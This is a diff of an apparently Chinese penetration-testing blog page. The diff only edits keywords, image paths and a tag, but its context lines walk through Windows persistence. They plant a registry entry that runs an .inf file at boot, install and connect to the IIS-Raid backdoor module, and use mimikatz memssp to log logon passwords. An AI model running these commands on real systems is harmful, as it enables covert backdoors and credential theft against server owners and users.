@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,权限维持," />
+    <meta name="keywords" content="内网渗透,权限维持," />
   
 
   <script>
@@ -263,29 +263,29 @@
 <p>创建注册表项，达到系统启动的时候自动执行test.inf 文件。注意：在系统重启执行完test.inf 文件之后，创建的注册表项会自动删除掉！</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">reg add hkcu\SOFTWARE\Microsoft\IEAK\GroupPolicy\PendingGPOs /v Count /t REG_DWORD /d 1</span><br><span class="line">reg add hkcu\SOFTWARE\Microsoft\IEAK\GroupPolicy\PendingGPOs /v Path1 /t REG_SZ /d &quot;c:\users\wtf\desktop\test.inf&quot;</span><br><span class="line">reg add hkcu\SOFTWARE\Microsoft\IEAK\GroupPolicy\PendingGPOs /v Section1 /t REG_SZ /d &quot;DefaultInstall&quot;</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/058/image-20220816214804000.jpg" alt="image-20220816214804000"></p>
+<p><img src="/images/notes/056/image-20220816214804000.jpg" alt="image-20220816214804000"></p>
 <h6 id="IIS-RAID-后门"><a href="#IIS-RAID-后门" class="headerlink" title="IIS RAID 后门"></a>IIS RAID 后门</h6><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">后门地址:https://github.com/0x09AL/IIS-Raid</span><br></pre></td></tr></table></figure>
 
 <p>安装后门方法：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">需要管理员权限进行，命令行安装添加后门模块</span><br><span class="line">C:\Windows\system32\inetsrv\APPCMD.EXE install module /name:test /image:&quot;c:\Users\test1.WTF\Desktop\\IIS-Backdoor.dll&quot; /add:true</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/058/image-20220816214804001.png" alt="image-20220816214804001"></p>
+<p><img src="/images/notes/056/image-20220816214804001.png" alt="image-20220816214804001"></p>
 <p>查看已安装模块：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"></span><br></pre></td></tr></table></figure>
 
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">C:\Windows\system32\inetsrv\APPCMD.EXE list module</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/058/image-20220816214804002.png" alt="image-20220816214804002"></p>
+<p><img src="/images/notes/056/image-20220816214804002.png" alt="image-20220816214804002"></p>
 <p>连接后门</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">#连接密码可以在编译生成dll文件的时候进行修改，具体位置在</span><br><span class="line">python3 iis_controller.py --url http://192.168.216.139/ --password SIMPLEPASS</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/058/image-20220816214804003.png" alt="image-20220816214804003"></p>
+<p><img src="/images/notes/056/image-20220816214804003.png" alt="image-20220816214804003"></p>
 <p>连接后门执行命令</p>
-<p><img src="/images/notes/058/image-20220816214804004.png" alt="image-20220816214804004"></p>
+<p><img src="/images/notes/056/image-20220816214804004.png" alt="image-20220816214804004"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">使用iis_controller.py 进行连接时，默认使用编码为utf-8,在显示中文的情况下会出错导致退出当前连接。</span><br><span class="line">解决方法：</span><br><span class="line">根据目标主机编码格式修改对应的编码，在iis_controller.py的第64行可以进行修改</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/058/image-20220816214804005.png" alt="image-20220816214804005"></p>
-<p><img src="/images/notes/058/image-20220816214804006.png" alt="image-20220816214804006"></p>
+<p><img src="/images/notes/056/image-20220816214804005.png" alt="image-20220816214804005"></p>
+<p><img src="/images/notes/056/image-20220816214804006.png" alt="image-20220816214804006"></p>
 <h3 id="权限维持"><a href="#权限维持" class="headerlink" title="权限维持"></a>权限维持</h3><p>一.注入lassa.exe 记住密码维持权限<br>1.使用mimikatz将伪造的SSP注入内存，这样做不会在系统中留下二进制文件，但如果域控重启，被注入的内存的伪造的SSP将会丢失。<br>只要系统不重启，用户在登录时输入的账号密码将会被记录在 C:\Windows\System32\mimilsa.log中。</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">privilege::debug</span><br><span class="line">misc::memssp</span><br></pre></td></tr></table></figure>
 
@@ -332,12 +332,6 @@
       <span>
         
           <i class="iconfont icon-06tags"></i>标签: 
-          
-          <span class="span--tag">
-            <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
-              #域渗透
-            </a>
-          </span>
           
           <span class="span--tag">
             <a href="/tags/%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/">
